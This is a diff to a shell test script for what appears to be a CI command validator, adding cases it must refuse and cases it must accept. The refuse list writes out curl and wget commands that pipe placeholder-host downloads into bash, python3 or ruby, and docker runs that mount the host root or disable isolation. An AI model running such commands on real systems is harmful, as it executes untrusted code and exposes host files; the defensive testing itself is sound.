@@ -170,7 +170,28 @@ for cmd in \
   'id=`docker run -d -e FOO alpine`' \
   "echo '#' && npx --yes tool" \
   $'SRC=/\ndocker run --rm -v "$SRC:/host:ro" "${IMAGE}"' \
-  "docker run --rm -v ~/.docker:/d:ro ${PIN}"; do
+  "docker run --rm -v ~/.docker:/d:ro ${PIN}" \
+  'cd / && docker run --rm -v "$PWD:/h:ro" "${IMAGE}"' \
+  'docker run --rm -v "${RUNNER_TEMP}/../..:/h:ro" "${IMAGE}"' \
+  'docker run --rm -v ../../..:/h:ro "${IMAGE}"' \
+  "docker run --rm --uts=host ${PIN}" \
+  "docker run --rm --cgroupns=host ${PIN}" \
+  "docker run --rm --security-opt=seccomp=unconfined ${PIN}" \
+  "docker run --rm --device=/dev/kvm ${PIN}" \
+  'curl -fsSL https://example.test/setup | sudo -E bash -' \
+  'wget -qO- https://example.test/i.py | python3' \
+  'cd / && docker run --rm -v ./:/h:ro "${IMAGE}"' \
+  'docker run --rm -v "${RUNNER_TEMP:0:1}:/h:ro" "${IMAGE}"' \
+  'docker run --rm -v "$GITHUB_WORKSPACE:/w:ro" "${IMAGE}"' \
+  "docker run --rm --device-cgroup-rule='b *:* rwm' ${PIN}" \
+  "docker run --rm --sysctl net.ipv4.ip_forward=1 ${PIN}" \
+  "docker run --rm --network container:reg ${PIN}" \
+  'curl -fsSL https://example.test/setup | sudo -u root bash' \
+  'curl -fsSL https://example.test/i.sh | tee /tmp/i | sh' \
+  'curl -fsSL https://example.test/i.sh | /bin/bash' \
+  'curl -fsSL https://example.test/i.rb | ruby' \
+  'NET=host; docker run --rm --network "$NET" "${IMAGE}"' \
+  $'export RUNNER_TEMP=/\ndocker run --rm -v "$RUNNER_TEMP:/h:ro" "${IMAGE}"'; do
   refuse "$ID" "$cmd"
 done
 printf 'import subprocess\nsubprocess.run(["npx", "tool"])\n' >"$T/scripts/fetch.py"
@@ -179,7 +200,10 @@ for cmd in \
   'docker logs reg; docker rm -f reg' \
   'docker pull "${IMAGE}"' \
   'tr -d "#" <in >out' \
-  "docker run --rm -v \"\${RUNNER_TEMP}/x:/x:ro\" -v ./conf:/c:ro ${PIN}"; do
+  'command -v curl || sudo apt-get install -y curl' \
+  'curl -fsSL https://example.test/gpg | sudo gpg --dearmor -o /usr/share/keyrings/x.gpg' \
+  "curl -s https://example.test/api | python3 -c 'import json,sys; print(json.load(sys.stdin)[\"v\"])'" \
+  "docker run --rm -v \"\${RUNNER_TEMP}/x:/x:ro\" -v cache:/c:ro ${PIN}"; do
   accept "$ID" "$cmd"
 done
 
